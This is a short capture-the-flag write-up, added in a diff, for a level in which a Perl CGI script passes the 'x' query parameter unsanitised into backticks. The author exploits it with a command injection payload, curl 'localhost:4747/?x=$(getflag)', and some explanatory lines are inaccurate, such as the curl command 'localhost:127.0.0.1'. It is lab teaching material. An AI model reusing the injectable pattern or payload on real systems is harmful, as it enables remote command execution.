@@ -1,0 +1,21 @@
+In level04 we find a perl file named level04.pl in our home directory
+if we read the file we get the following perl script:
+#!/usr/bin/perl
+# localhost:4747
+use CGI qw{param};
+print "Content-type: text/html\n\n";
+sub x {
+  $y = $_[0];
+  print `echo $y 2>&1`;
+}
+x(param("x"));
+This script makes use of CGI which means Common Gateway Interface
+that just allows us to do web related stuff while using perl.
+if we curl: "curl localhost:127.0.0.1" to test the script running on port 4747 we get nothing
+this script has a flaw, as the other one it has the ability to run
+executables such as getflag the only difference is that this one 
+does it via a local server, the parameter 'y' will be our vulnerability
+its expecting a domain/url, but we can inject a shell command with the 
+url simultaneously like so: curl 'localhost:4747/?x=$(getflag)'.
+the script will first execute the subshell we created using the ?x=$() expression
+wich will prioritize our command and run getflag, granting us access the password
